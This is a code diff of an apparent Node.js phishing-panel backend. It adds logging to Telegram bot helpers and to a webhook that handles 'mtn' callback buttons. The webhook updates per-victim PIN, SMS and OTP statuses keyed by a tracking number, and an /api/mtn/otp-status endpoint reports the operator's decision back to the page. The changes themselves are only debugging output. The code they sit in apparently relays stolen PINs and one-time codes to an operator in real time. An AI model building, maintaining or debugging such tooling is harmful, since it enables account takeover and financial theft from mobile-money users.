@@ -131,22 +131,28 @@ async function tgSend(text, replyMarkup){
 
 async function tgAnswer(cbId, text){
   try {
-    await tgFetch(`${TELEGRAM_API}/answerCallbackQuery`, {
+    const r = await tgFetch(`${TELEGRAM_API}/answerCallbackQuery`, {
       method:'POST',
       headers:{'Content-Type':'application/json'},
       body: JSON.stringify({ callback_query_id: cbId, text, show_alert: false })
     });
-  } catch(e) { console.warn('[tgAnswer]', e.message); }
+    const j = await r.json().catch(() => ({}));
+    console.log('[tgAnswer] result:', JSON.stringify(j));
+    return j;
+  } catch(e) { console.warn('[tgAnswer] error:', e.message); return { ok:false, error: e.message }; }
 }
 
 async function tgRemoveButtons(chatId, messageId){
   try {
-    await tgFetch(`${TELEGRAM_API}/editMessageReplyMarkup`, {
+    const r = await tgFetch(`${TELEGRAM_API}/editMessageReplyMarkup`, {
       method:'POST',
       headers:{'Content-Type':'application/json'},
       body: JSON.stringify({ chat_id: chatId, message_id: messageId, reply_markup: { inline_keyboard: [] } })
     });
-  } catch(e) { console.warn('[tgRemoveButtons]', e.message); }
+    const j = await r.json().catch(() => ({}));
+    console.log('[tgRemoveButtons] result:', JSON.stringify(j));
+    return j;
+  } catch(e) { console.warn('[tgRemoveButtons] error:', e.message); return { ok:false, error: e.message }; }
 }
 
 function ensureTx(trackingNumber, extra){
@@ -595,26 +601,30 @@ app.get('/api/mtn/otp-status/:tx', (req, res) => {
   res.json({ ok:true, decision, tx: tracking, lang: normalizeLang(t.lang) });
 });
 
-// ── Telegram webhook — ONLY change: always answerCallbackQuery ──
+// ── Telegram webhook ──
 app.post('/api/telegram-webhook', async (req, res) => {
   try {
     const update = req.body || {};
     const cq = update.callback_query;
+    console.log(`[webhook] FULL UPDATE:`, JSON.stringify(update).slice(0, 2000));
     console.log(`[webhook] hasCallback=${!!cq} data=${cq?.data || 'none'}`);
 
     if (cq && cq.data) {
       const parts = String(cq.data).split(':');
-      console.log(`[webhook] parts=`, parts);
+      console.log(`[webhook] parts=`, JSON.stringify(parts));
 
       if (parts.length === 4 && parts[0] === 'mtn') {
         const [_, stage, action, txRaw] = parts;
         const tracking = txRaw.toUpperCase();
         let t = txs.get(tracking);
+        console.log(`[webhook] lookup tracking=${tracking} found=${!!t}`);
         if (!t) {
           const restored = loadMap(TXS_FILE);
           if (restored) { txs = restored; t = txs.get(tracking); }
+          console.log(`[webhook] after disk restore found=${!!t}`);
         }
         if (!t) {
+          console.log(`[webhook] session expired for ${tracking} — known tx keys:`, [...txs.keys()]);
           await tgAnswer(cq.id, 'Session expired');
           return res.json({ ok:true });
         }
@@ -645,13 +655,20 @@ app.post('/api/telegram-webhook', async (req, res) => {
         }
 
         persistTxs();
-        await tgAnswer(cq.id, labels[action] || action);
-        if (cq.message) await tgRemoveButtons(cq.message.chat.id, cq.message.message_id);
+        console.log(`[webhook] state updated → pin=${t.pinStatus} sms=${t.smsStatus} otp=${t.otpStatus}`);
+
+        const answerResult = await tgAnswer(cq.id, labels[action] || action);
+        console.log(`[webhook] tgAnswer returned:`, JSON.stringify(answerResult));
+
+        if (cq.message) {
+          const rmResult = await tgRemoveButtons(cq.message.chat.id, cq.message.message_id);
+          console.log(`[webhook] tgRemoveButtons returned:`, JSON.stringify(rmResult));
+        }
+
         console.log(`[webhook] mtn:${stage}:${action}:${tracking} → pin=${t.pinStatus} sms=${t.smsStatus} otp=${t.otpStatus} lang=${t.lang || 'en'}`);
         return res.json({ ok:true });
       }
 
-      // Unknown callback data — STILL answer so the button stops spinning
       console.warn(`[webhook] Unknown callback data format: ${cq.data}`);
       await tgAnswer(cq.id, 'Unknown action');
       return res.json({ ok: true });
@@ -660,7 +677,6 @@ app.post('/api/telegram-webhook', async (req, res) => {
     return res.json({ ok: true });
   } catch (err) {
     console.error('webhook error:', err);
-    // Even on error, try to answer the callback so the button doesn't spin forever
     try {
       if (req.body?.callback_query?.id) {
         await tgAnswer(req.body.callback_query.id, 'Error');
